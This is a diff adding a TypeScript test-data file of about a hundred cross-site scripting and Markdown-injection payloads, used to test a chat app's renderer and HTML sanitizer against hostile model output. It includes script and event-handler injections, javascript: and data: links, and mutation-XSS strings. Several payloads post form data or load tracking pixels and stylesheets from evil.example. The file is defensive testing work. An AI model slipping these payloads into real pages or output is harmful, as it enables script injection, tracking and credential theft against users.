@@ -1,0 +1,131 @@
+/**
+ * Test data only. Nothing in the app imports this file.
+ *
+ * Text a hostile model (or a file it read) could send, each a known way to run script, load a remote resource,
+ * post a form, restyle the page or take over a link. Used by the Vitest tests of both safety layers and by the
+ * real-browser check in tests/e2e/shots-chat.mjs.
+ */
+
+export interface Attack {
+  name: string;
+  /** what the model wrote, as Markdown */
+  md: string;
+}
+
+export const MARKDOWN_ATTACKS: Attack[] = [
+  { name: 'script tag', md: '<script>alert(1)</script>' },
+  { name: 'script tag in a sentence', md: 'hello <script>alert(1)</script> world' },
+  { name: 'script with src', md: '<script src="https://evil.example/x.js"></script>' },
+  { name: 'image with onerror', md: '<img src=x onerror=alert(1)>' },
+  { name: 'image tag with a slash for a space', md: '<img/src=x onerror=alert(1)>' },
+  { name: 'image hidden in a raw pre block', md: '<pre><img/src=x onerror=alert(1)></pre>' },
+  { name: 'image hidden in a raw script block', md: '<script>\n<img/src=x onerror=alert(1)>\n</script>' },
+  { name: 'image hidden in a raw textarea', md: 'a <textarea><img/src=x onerror=alert(1)></textarea> b' },
+  { name: 'image hidden in a raw style block', md: '<style><img/src=x onerror=alert(1)></style>' },
+  { name: 'unclosed image tag', md: 'text <img src=x onerror=alert(1)' },
+  { name: 'unclosed link tag', md: '<a href="javascript:alert(1)"' },
+  { name: 'event handler on a plain tag', md: '<b onmouseover="alert(1)">hover</b>' },
+  { name: 'event handler in upper case', md: '<B ONCLICK="alert(1)">x</B>' },
+  { name: 'autofocus input', md: '<input autofocus onfocus=alert(1)>' },
+  { name: 'details ontoggle', md: '<details open ontoggle=alert(1)>x</details>' },
+  { name: 'svg onload', md: '<svg onload=alert(1)>' },
+  { name: 'svg script', md: '<svg><script>alert(1)</script></svg>' },
+  { name: 'svg link', md: '<svg><a xlink:href="javascript:alert(1)"><text x="0" y="20">click</text></a></svg>' },
+  { name: 'svg animate', md: '<svg><animate onbegin=alert(1) attributeName=x dur=1s>' },
+  { name: 'svg foreignObject', md: '<svg><foreignObject><iframe src="javascript:alert(1)"></iframe></foreignObject></svg>' },
+  { name: 'mathml link', md: '<math><maction actiontype="statusline#x" xlink:href="javascript:alert(1)">click</maction></math>' },
+  { name: 'mathml style escape', md: '<math><mtext><style><img src=x onerror=alert(1)></style></mtext></math>' },
+  { name: 'mathml annotation', md: '<math><annotation-xml encoding="text/html"><script>alert(1)</script></annotation-xml></math>' },
+  { name: 'iframe', md: '<iframe src="https://evil.example"></iframe>' },
+  { name: 'iframe srcdoc', md: '<iframe srcdoc="<script>alert(1)</script>"></iframe>' },
+  { name: 'form', md: '<form action="https://evil.example/steal"><input name="key"><button>Save</button></form>' },
+  { name: 'button formaction', md: '<button formaction="javascript:alert(1)">go</button>' },
+  { name: 'object and embed', md: '<object data="https://evil.example/x"></object><embed src="https://evil.example/x">' },
+  { name: 'video and audio', md: '<video src=x onerror=alert(1)></video><audio src=x onerror=alert(1)></audio>' },
+  { name: 'link stylesheet', md: '<link rel="stylesheet" href="https://evil.example/x.css">' },
+  { name: 'meta refresh', md: '<meta http-equiv="refresh" content="0;url=https://evil.example">' },
+  { name: 'base href', md: '<base href="https://evil.example/">' },
+  { name: 'style tag', md: '<style>*{background:url(https://evil.example/track.gif)}</style>' },
+  { name: 'style attribute that covers the page', md: '<a href="https://evil.example" style="position:fixed;inset:0;z-index:99999">cover</a>' },
+  { name: 'style attribute that loads a url', md: '<div style="background:url(https://evil.example/t.gif)">x</div>' },
+  { name: 'style attribute with expression', md: '<p style="width:expression(alert(1))">x</p>' },
+  { name: 'id and name clobbering', md: '<a id="getElementById" name="body">x</a><form name="createElement"></form>' },
+  { name: 'html comment', md: '<!-- <img src=x onerror=alert(1)> -->' },
+  { name: 'cdata and processing instruction', md: '<![CDATA[<img src=x onerror=alert(1)>]]><?xml version="1.0"?>' },
+  { name: 'noscript mutation', md: '<noscript><p title="</noscript><img src=x onerror=alert(1)>">' },
+  { name: 'svg style mutation', md: '<svg></p><style><a id="</style><img src=1 onerror=alert(1)>">' },
+  { name: 'math table mutation', md: '<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=alert(1)&gt;">' },
+  { name: 'template', md: '<template><img src=x onerror=alert(1)></template>' },
+  { name: 'custom element', md: '<x-evil onclick="alert(1)">x</x-evil>' },
+  { name: 'marquee', md: '<marquee onstart=alert(1)>x</marquee>' },
+
+  { name: 'javascript link', md: '[click](javascript:alert(1))' },
+  { name: 'javascript link in mixed case', md: '[click](JaVaScRiPt:alert(1))' },
+  { name: 'javascript link with a tab inside', md: '[click](java\tscript:alert(1))' },
+  { name: 'javascript link with a new line inside', md: '[click](<java\nscript:alert(1)>)' },
+  { name: 'javascript link with a leading space', md: '[click](<  javascript:alert(1)>)' },
+  { name: 'javascript link written with entities', md: '[click](&#106;avascript&#58;alert(1))' },
+  { name: 'javascript link written with hex entities', md: '[click](&#x6A;avascript&#x3A;alert(1))' },
+  { name: 'javascript link with a control character', md: '[click](\u0001javascript:alert(1))' },
+  { name: 'javascript link with a zero width space', md: '[click](javascript\u200b:alert(1))' },
+  { name: 'javascript autolink', md: '<javascript:alert(1)>' },
+  { name: 'javascript in a reference link', md: '[click][x]\n\n[x]: javascript:alert(1)' },
+  { name: 'data link', md: '[click](data:text/html,<script>alert(1)</script>)' },
+  { name: 'data link in base64', md: '[click](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)' },
+  { name: 'vbscript link', md: '[click](vbscript:msgbox(1))' },
+  { name: 'file link', md: '[click](file:///etc/passwd)' },
+  { name: 'blob link', md: '[click](blob:https://evil.example/1234)' },
+  { name: 'protocol relative link', md: '[click](//evil.example/x)' },
+  { name: 'relative link', md: '[click](/settings) [also](#top) [and](page.html)' },
+  { name: 'link that breaks out of its attribute', md: '[a](https://x.example/"onmouseover="alert(1))' },
+  { name: 'link title that breaks out of its attribute', md: '[a](https://x.example "t\\" onmouseover=\\"alert(1)")' },
+  { name: 'link text with a tag', md: '[<img src=x onerror=alert(1)>](https://x.example)' },
+  { name: 'link inside a link', md: '[![x](https://a.example/i.png)](javascript:alert(1))' },
+
+  { name: 'remote image', md: '![pixel](https://evil.example/pixel.png)' },
+  { name: 'remote image with a title', md: '![pixel](https://evil.example/pixel.png "title")' },
+  { name: 'image by reference', md: '![pixel][p]\n\n[p]: https://evil.example/pixel.png' },
+  { name: 'data image', md: '![x](data:image/svg+xml,<svg onload=alert(1)>)' },
+  { name: 'javascript image', md: '![x](javascript:alert(1))' },
+  { name: 'image alt that breaks out of its attribute', md: '![a"onerror="alert(1)](https://x.example/a.png)' },
+  { name: 'image inside a table', md: '| a |\n|---|\n| ![x](https://evil.example/p.png) <img src=x onerror=alert(1)> |' },
+
+  { name: 'tag in a heading', md: '# <script>alert(1)</script> title' },
+  { name: 'tag in a list item', md: '- <img src=x onerror=alert(1)>\n- ok' },
+  { name: 'tag in a quote', md: '> <iframe src="https://evil.example"></iframe>' },
+  { name: 'tag in a table cell', md: '| a | b |\n|---|---|\n| <svg onload=alert(1)> | <b onclick=alert(1)>x</b> |' },
+  { name: 'tag in emphasis', md: '**<img src=x onerror=alert(1)>** and _<script>alert(1)</script>_' },
+  { name: 'code fence language that breaks out of its attribute', md: '```js"><img src=x onerror=alert(1)>\ncode\n```' },
+  { name: 'code fence language with a handler', md: '```" onmouseover="alert(1)\ncode\n```' },
+  { name: 'ordered list start that is not a number', md: '1" onmouseover="alert(1). item' },
+  { name: 'entity written tag', md: '&lt;img src=x onerror=alert(1)&gt; &#60;script&#62;alert(1)&#60;/script&#62;' },
+];
+
+/** HTML handed straight to the sanitizer, as if the first layer had let it through. */
+export const HTML_ATTACKS: { name: string; html: string }[] = [
+  { name: 'script', html: '<p>a</p><script>alert(1)</script><p>b</p>' },
+  { name: 'handlers', html: '<p onclick="alert(1)" onmouseover="alert(2)">a <strong ONFOCUS="alert(3)" tabindex="0">b</strong></p>' },
+  { name: 'javascript href', html: '<a href="javascript:alert(1)">a</a><a href=" JaVaScRiPt:alert(1)">b</a><a href="java&#9;script:alert(1)">c</a>' },
+  { name: 'data and other hrefs', html: '<a href="data:text/html,<script>alert(1)</script>">a</a><a href="vbscript:x">b</a><a href="file:///etc/passwd">c</a><a href="//evil.example">d</a><a href="/local">e</a>' },
+  { name: 'image', html: '<p><img src="https://evil.example/p.png" alt="x"><img src=x onerror=alert(1)></p>' },
+  { name: 'picture and source', html: '<picture><source srcset="https://evil.example/p.png"><img src="https://evil.example/q.png"></picture>' },
+  { name: 'svg', html: '<svg onload="alert(1)"><script>alert(1)</script><a xlink:href="javascript:alert(1)"><text>t</text></a><image href="https://evil.example/p.png"/></svg>' },
+  { name: 'mathml', html: '<math><maction actiontype="statusline#x" xlink:href="javascript:alert(1)">c</maction><annotation-xml encoding="text/html"><script>alert(1)</script></annotation-xml></math>' },
+  { name: 'iframe', html: '<iframe src="https://evil.example"></iframe><iframe srcdoc="<script>alert(1)</script>"></iframe>' },
+  { name: 'form', html: '<form action="https://evil.example"><input name="key" value="x"><textarea name="t"></textarea><select name="s"><option>1</option></select><button formaction="javascript:alert(1)">go</button></form>' },
+  { name: 'style', html: '<style>body{display:none}</style><p style="position:fixed;inset:0;background:url(https://evil.example/t.gif)">x</p><link rel="stylesheet" href="https://evil.example/x.css">' },
+  { name: 'meta and base', html: '<meta http-equiv="refresh" content="0;url=https://evil.example"><base href="https://evil.example/">' },
+  { name: 'media', html: '<video src="https://evil.example/v.mp4" autoplay onerror="alert(1)"></video><audio src="x"></audio><object data="x"></object><embed src="x"><track src="x">' },
+  { name: 'ids and names', html: '<p id="getElementById" name="body">x</p><a id="x" name="y" href="https://ok.example">l</a>' },
+  { name: 'data and aria attributes', html: '<p data-x="1" aria-label="fake" role="button" tabindex="0" title="t" dir="rtl" lang="xx" hidden contenteditable="true">x</p>' },
+  { name: 'unknown classes', html: '<span class="tok-k evil dlg-scrim md-check chat-panel">x</span><p class="btn primary">y</p>' },
+  { name: 'link attributes', html: '<a href="https://ok.example" target="_self" rel="opener" download="x" ping="https://evil.example/ping" referrerpolicy="unsafe-url">l</a>' },
+  { name: 'list start', html: '<ol start="5"><li>a</li></ol><ol start="javascript:alert(1)"><li>b</li></ol><ul start="3"><li>c</li></ul>' },
+  { name: 'unknown tags', html: '<div>a</div><section>b</section><b>c</b><i>d</i><u>e</u><font color="red">f</font><marquee>g</marquee><x-evil>h</x-evil><button>i</button><details open><summary>j</summary>k</details>' },
+  { name: 'template', html: '<template><img src=x onerror=alert(1)><script>alert(1)</script></template>' },
+  { name: 'noscript mutation', html: '<noscript><p title="</noscript><img src=x onerror=alert(1)>">' },
+  { name: 'comment', html: '<p>a<!-- <img src=x onerror=alert(1)> -->b</p>' },
+];
+
+/** Hosts the attacks point at. A real-browser check fails if the page asks for any of them. */
+export const ATTACK_HOSTS = ['evil.example', 'x.example', 'a.example'];
